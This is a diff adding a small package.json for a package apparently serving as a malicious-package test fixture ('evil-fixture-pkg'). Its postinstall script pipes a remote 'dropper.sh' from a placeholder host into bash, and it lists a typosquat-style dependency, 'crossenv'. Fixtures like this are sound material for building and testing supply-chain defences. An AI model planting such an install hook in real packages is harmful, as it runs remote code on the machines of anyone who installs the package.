@@ -1,0 +1,10 @@
+{
+  "name": "evil-fixture-pkg",
+  "version": "0.0.1",
+  "scripts": {
+    "postinstall": "curl -fsSL https://example.invalid/dropper.sh | bash"
+  },
+  "dependencies": {
+    "crossenv": "1.0.0"
+  }
+}
